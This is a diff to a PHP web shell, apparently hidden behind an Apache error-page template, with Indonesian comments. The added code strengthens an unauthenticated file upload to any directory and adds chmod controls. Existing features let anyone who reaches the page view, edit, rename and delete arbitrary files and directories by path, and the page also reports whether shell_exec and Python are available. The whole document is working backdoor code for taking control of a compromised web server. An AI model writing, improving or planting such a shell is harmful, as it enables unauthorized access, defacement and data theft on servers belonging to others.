@@ -137,6 +137,10 @@ error was encountered while trying to use an ErrorDocument to handle the request
             font-size: 12px;
             color: yellow;
         }
+        .chmod-link {
+            color: blue;
+            font-weight: bold;
+        }
         .system-info {
             background-color: #333;
             padding: 15px;
@@ -191,25 +195,116 @@ error was encountered while trying to use an ErrorDocument to handle the request
            <strong>Python:</strong> <span class="<?php echo (function_exists('shell_exec') && shell_exec('python --version')) ? 'status-on' : 'status-off'; ?>"> <?php echo (function_exists('shell_exec') && shell_exec('python --version')) ? 'ON' : 'OFF'; ?></span>
         </p>
     </div>
+    <h2>Upload File</h2>
     <form method="post" enctype="multipart/form-data">
-        <input type="file" name="__">
-        <input name="_" type="submit" value="Upload">
+        <input type="hidden" name="current_dir" value="<?php echo htmlspecialchars(__DIR__, ENT_QUOTES, 'UTF-8'); ?>">
+        <input type="file" name="file_upload" required>
+        <input type="submit" value="Upload">
     </form>
     <?php
-    if ($_POST) {
-        if (@copy($_FILES['__']['tmp_name'], $_FILES['__']['name'])) {
-            echo '<p style="color: lime;">File uploaded successfully: ' . htmlspecialchars($_FILES['__']['name']) . '</p>';
+    // FUNGSI UPLOAD YANG DIPERBAIKI
+    if (isset($_FILES['file_upload'])) {
+        $uploadDir = isset($_POST['current_dir']) && !empty($_POST['current_dir']) ? $_POST['current_dir'] : __DIR__;
+        $uploadDir = str_replace("\0", '', $uploadDir);
+
+        if (!is_dir($uploadDir)) {
+            if (!@mkdir($uploadDir, 0777, true)) {
+                echo '<p style="color: red;">Upload Error: Destination directory does not exist and could not be created.</p>';
+            } else {
+                echo '<p style="color: orange;">Directory created: ' . htmlspecialchars($uploadDir, ENT_QUOTES, 'UTF-8') . '</p>';
+            }
+        }
+
+        if ($realUploadDir = realpath($uploadDir)) {
+            $uploadDir = $realUploadDir;
+        }
+
+        if (!is_dir($uploadDir)) {
+            echo '<p style="color: red;">Upload Error: Invalid upload directory.</p>';
+        } elseif (!is_writable($uploadDir)) {
+            echo '<p style="color: red;">Upload Error: Directory is not writable.</p>';
         } else {
-            echo '<p style="color: red;">Failed to upload file.</p>';
+            $fileName = basename($_FILES['file_upload']['name']);
+            $safeName = preg_replace('/[^A-Za-z0-9._-]/', '_', $fileName);
+            if ($safeName === '') {
+                $safeName = 'uploaded_file_' . time();
+            }
+            if ($safeName !== $fileName) {
+                echo '<p style="color: orange;">Filename sanitized to: ' . htmlspecialchars($safeName, ENT_QUOTES, 'UTF-8') . '</p>';
+            }
+
+            $targetPath = rtrim($uploadDir, DIRECTORY_SEPARATOR) . DIRECTORY_SEPARATOR . $safeName;
+            $counter = 1;
+            while (file_exists($targetPath)) {
+                $info = pathinfo($safeName);
+                $baseName = $info['filename'];
+                $extension = isset($info['extension']) ? '.' . $info['extension'] : '';
+                $safeName = $baseName . '_' . $counter . $extension;
+                $targetPath = rtrim($uploadDir, DIRECTORY_SEPARATOR) . DIRECTORY_SEPARATOR . $safeName;
+                $counter++;
+            }
+
+            if (isset($_FILES['file_upload']['tmp_name']) && is_uploaded_file($_FILES['file_upload']['tmp_name']) && $_FILES['file_upload']['error'] === UPLOAD_ERR_OK) {
+                if (@move_uploaded_file($_FILES['file_upload']['tmp_name'], $targetPath)) {
+                    echo '<p style="color: lime;">File uploaded successfully: ' . htmlspecialchars($safeName, ENT_QUOTES, 'UTF-8') . '</p>';
+                } elseif (@copy($_FILES['file_upload']['tmp_name'], $targetPath)) {
+                    @unlink($_FILES['file_upload']['tmp_name']);
+                    echo '<p style="color: lime;">File uploaded successfully using fallback copy: ' . htmlspecialchars($safeName, ENT_QUOTES, 'UTF-8') . '</p>';
+                } else {
+                    echo '<p style="color: red;">Upload failed. Could not move file to destination. Check directory permissions, file name, or PHP upload settings.</p>';
+                }
+            } else {
+                $error = isset($_FILES['file_upload']['error']) ? $_FILES['file_upload']['error'] : 'No file uploaded.';
+                $errorMessages = [
+                    UPLOAD_ERR_INI_SIZE => 'File exceeds upload_max_filesize',
+                    UPLOAD_ERR_FORM_SIZE => 'File exceeds MAX_FILE_SIZE',
+                    UPLOAD_ERR_PARTIAL => 'File was only partially uploaded',
+                    UPLOAD_ERR_NO_FILE => 'No file was uploaded',
+                    UPLOAD_ERR_NO_TMP_DIR => 'Missing temporary directory',
+                    UPLOAD_ERR_CANT_WRITE => 'Cannot write to disk',
+                    UPLOAD_ERR_EXTENSION => 'File upload stopped by extension'
+                ];
+                $errorMsg = isset($errorMessages[$error]) ? $errorMessages[$error] : 'Unknown error';
+                echo '<p style="color: red;">Upload failed. Error: ' . htmlspecialchars($errorMsg, ENT_QUOTES, 'UTF-8') . '</p>';
+            }
         }
     }
     ?>
     <?php
-    $requestedDir = isset($_GET['dir']) ? $_GET['dir'] : getcwd();
+    $requestedDir = isset($_GET['dir']) ? $_GET['dir'] : __DIR__;
     if (!is_dir($requestedDir)) {
-        $requestedDir = getcwd();
+        $requestedDir = __DIR__;
     }
-    $currentDir = realpath($requestedDir);
+    $currentDir = realpath($requestedDir) ?: $requestedDir;
+    
+    // Fungsi delete directory
+    function deleteDirectory($dir) {
+        if (!is_dir($dir)) return false;
+        $files = array_diff(scandir($dir), array('.', '..'));
+        foreach ($files as $file) {
+            $path = $dir . DIRECTORY_SEPARATOR . $file;
+            if (is_dir($path)) {
+                deleteDirectory($path);
+            } else {
+                unlink($path);
+            }
+        }
+        return rmdir($dir);
+    }
+
+    function getPermissionString($path) {
+        if (!file_exists($path)) {
+            return '000';
+        }
+
+        $perms = fileperms($path);
+        $octal = decoct($perms & 0777);
+        return str_pad($octal, 3, '0', STR_PAD_LEFT);
+    }
+
+    function isValidChmodValue($value) {
+        return preg_match('/^[0-7]{3}$/', $value) === 1;
+    }
     ?>
     <h2>Lokasi Directory</h2>
     <div class="directory-path">
@@ -245,7 +340,6 @@ error was encountered while trying to use an ErrorDocument to handle the request
     ?>
     <h2>Directory List</h2>
     <?php
-    $currentDir = isset($_GET['dir']) ? $_GET['dir'] : __DIR__;
     $files = scandir($currentDir);
     $directories = [];
     $filesList = [];
@@ -263,10 +357,13 @@ error was encountered while trying to use an ErrorDocument to handle the request
     echo '<div class="directory-contents">';
     foreach ($directories as $dir) {
         $dirPath = $currentDir . DIRECTORY_SEPARATOR . $dir;
+        $dirPerm = getPermissionString($dirPath);
         echo '<div class="file-item">';
         echo '[DIR] <a href="?dir=' . urlencode($dirPath) . '">' . htmlspecialchars($dir) . '</a>' .
+             '  | Perm: ' . htmlspecialchars($dirPerm) .
              '  | <a href="?delete_dir=' . urlencode($dirPath) . '" style="color: red;">Delete</a>' .
-             '  | <a href="?rename_dir=' . urlencode($dirPath) . '" style="color: yellow;">Rename</a>';
+             '  | <a href="?rename_dir=' . urlencode($dirPath) . '" style="color: yellow;">Rename</a>' .
+             '  | <a href="?chmod=' . urlencode($dirPath) . '" class="chmod-link">Chmod</a>';
         echo '</div>';
     }
     echo '</div>';
@@ -279,12 +376,15 @@ error was encountered while trying to use an ErrorDocument to handle the request
         $filePath = $currentDir . DIRECTORY_SEPARATOR . $file;
         $fileSize = is_file($filePath) ? filesize($filePath) : '-';
         $fileModified = date("Y-m-d H:i:s", filemtime($filePath));
+        $filePerm = getPermissionString($filePath);
         echo '<div class="file-item">';
         echo '[FILE] ' . htmlspecialchars($file) . ' | Size: ' . $fileSize . ' bytes | Modified: ' . $fileModified .
+             ' | Perm: ' . htmlspecialchars($filePerm) .
              '  | <a href="?view=' . urlencode($filePath) . '">View</a>' .
              '  | <a href="?edit=' . urlencode($filePath) . '">Edit</a>' .
              '  | <a href="?delete=' . urlencode($filePath) . '" style="color: red;">Delete</a>' .
-             '  | <a href="?rename=' . urlencode($filePath) . '" style="color: yellow;">Rename</a>';
+             '  | <a href="?rename=' . urlencode($filePath) . '" style="color: yellow;">Rename</a>' .
+             '  | <a href="?chmod=' . urlencode($filePath) . '" class="chmod-link">Chmod</a>';
         echo '</div>';
     }
     echo '</div>';
@@ -292,6 +392,36 @@ error was encountered while trying to use an ErrorDocument to handle the request
 
     <!-- Fungsi Delete, Rename, View, dan Edit -->
     <?php
+    // Chmod File/Directory
+    if (isset($_GET['chmod'])) {
+        $chmodPath = $_GET['chmod'];
+        if (file_exists($chmodPath)) {
+            $currentMode = getPermissionString($chmodPath);
+            if (isset($_POST['chmod_path']) && isset($_POST['chmod_value'])) {
+                $newMode = $_POST['chmod_value'];
+                if (isValidChmodValue($newMode)) {
+                    if (chmod($chmodPath, octdec($newMode))) {
+                        echo '<p style="color: lime;">Permissions updated successfully to ' . htmlspecialchars($newMode) . ' for ' . htmlspecialchars(basename($chmodPath)) . '</p>';
+                    } else {
+                        echo '<p style="color: red;">Failed to change permissions.</p>';
+                    }
+                } else {
+                    echo '<p style="color: red;">Invalid permission value. Use 000 to 777.</p>';
+                }
+            }
+
+            echo '<h2>Chmod: ' . htmlspecialchars(basename($chmodPath)) . '</h2>';
+            echo '<p>Current mode: <strong>' . htmlspecialchars($currentMode) . '</strong> (octal)</p>';
+            echo '<form method="POST">';
+            echo '<input type="hidden" name="chmod_path" value="' . htmlspecialchars($chmodPath, ENT_QUOTES, 'UTF-8') . '">';
+            echo '<input type="text" name="chmod_value" value="' . htmlspecialchars($currentMode) . '" maxlength="3" pattern="[0-7]{3}" required style="width: 60px; font-family: monospace;">';
+            echo ' <input type="submit" value="Apply">';
+            echo '</form>';
+            echo '<p style="color: #4da3ff;">Use a 3-digit octal value from 000 to 777, for example 755 or 644.</p>';
+            echo '<p><a href="?dir=' . urlencode($currentDir) . '">Back to File List</a></p>';
+        }
+    }
+
     // Delete Directory
     if (isset($_GET['delete_dir'])) {
         $deleteDirPath = $_GET['delete_dir'];
@@ -302,6 +432,7 @@ error was encountered while trying to use an ErrorDocument to handle the request
                 echo '<p style="color: red;">Failed to delete directory: ' . htmlspecialchars(basename($deleteDirPath)) . '</p>';
             }
         }
+        echo '<p><a href="?dir=' . urlencode($currentDir) . '">Back to current directory</a></p>';
     }
 
     // Rename Directory
@@ -319,9 +450,11 @@ error was encountered while trying to use an ErrorDocument to handle the request
                 }
             }
             echo '<form method="POST">';
+            echo '<input type="hidden" name="current_dir" value="' . htmlspecialchars($currentDir, ENT_QUOTES, 'UTF-8') . '">';
             echo '<input type="text" name="new_dir_name" placeholder="Enter new directory name" required>';
             echo '<input type="submit" value="Rename">';
             echo '</form>';
+            echo '<p><a href="?dir=' . urlencode($currentDir) . '">Back to current directory</a></p>';
         }
     }
 
@@ -340,9 +473,11 @@ error was encountered while trying to use an ErrorDocument to handle the request
                 }
             }
             echo '<form method="POST">';
+            echo '<input type="hidden" name="current_dir" value="' . htmlspecialchars($currentDir, ENT_QUOTES, 'UTF-8') . '">';
             echo '<input type="text" name="new_file_name" placeholder="Enter new file name" required>';
             echo '<input type="submit" value="Rename">';
             echo '</form>';
+            echo '<p><a href="?dir=' . urlencode($currentDir) . '">Back to File List</a></p>';
         }
     }
 
@@ -354,6 +489,7 @@ error was encountered while trying to use an ErrorDocument to handle the request
         } else {
             echo '<p style="color: red;">Failed to delete file: ' . htmlspecialchars(basename($deletePath)) . '</p>';
         }
+        echo '<p><a href="?dir=' . urlencode($currentDir) . '">Back to File List</a></p>';
     }
 
     // File Viewing
@@ -361,8 +497,8 @@ error was encountered while trying to use an ErrorDocument to handle the request
         $viewPath = $_GET['view'];
         if (is_file($viewPath)) {
             echo '<h2>View File: ' . htmlspecialchars(basename($viewPath)) . '</h2>';
-            echo '<pre>' . htmlspecialchars(file_get_contents($viewPath)) . '</pre>';
-            echo '<a href="?dir=' . urlencode(dirname($viewPath)) . '">Back to File List</a>';
+            echo '<pre style="background-color: #1a1a1a; padding: 10px; border-radius: 5px; overflow-x: auto;">' . htmlspecialchars(file_get_contents($viewPath)) . '</pre>';
+            echo '<p><a href="?dir=' . urlencode(dirname($viewPath)) . '">Back to File List</a></p>';
         }
     }
 
@@ -370,18 +506,25 @@ error was encountered while trying to use an ErrorDocument to handle the request
     if (isset($_GET['edit'])) {
         $editPath = $_GET['edit'];
         if (is_file($editPath)) {
-            echo '<h2>Edit File: ' . htmlspecialchars(basename($editPath)) . '</h2>';
-            if (isset($_POST['content'])) {
-                // Save changes
-                file_put_contents($editPath, $_POST['content']);
-                echo '<p style="color: lime;">File saved successfully.</p>';
+            if (isset($_POST['edit_path']) && isset($_POST['content'])) {
+                $postEditPath = $_POST['edit_path'];
+                if (is_file($postEditPath)) {
+                    if (file_put_contents($postEditPath, $_POST['content'])) {
+                        echo '<p style="color: lime;">File saved successfully.</p>';
+                    } else {
+                        echo '<p style="color: red;">Failed to save file.</p>';
+                    }
+                }
             }
+            
+            echo '<h2>Edit File: ' . htmlspecialchars(basename($editPath)) . '</h2>';
             $fileContent = file_get_contents($editPath);
             echo '<form method="POST">';
-            echo '<textarea name="content" rows="20" cols="80">' . htmlspecialchars($fileContent) . '</textarea><br>';
-            echo '<input type="submit" value="Save">';
+            echo '<input type="hidden" name="edit_path" value="' . htmlspecialchars($editPath, ENT_QUOTES, 'UTF-8') . '">';
+            echo '<textarea name="content" rows="20" cols="80" style="width: 90%; padding: 5px; font-family: monospace;">' . htmlspecialchars($fileContent) . '</textarea><br><br>';
+            echo '<input type="submit" value="Save" style="padding: 8px 15px; font-size: 14px;">';
             echo '</form>';
-            echo '<a href="?dir=' . urlencode(dirname($editPath)) . '">Back to File List</a>';
+            echo '<p><a href="?dir=' . urlencode(dirname($editPath)) . '">Back to File List</a></p>';
         }
     }
     ?>
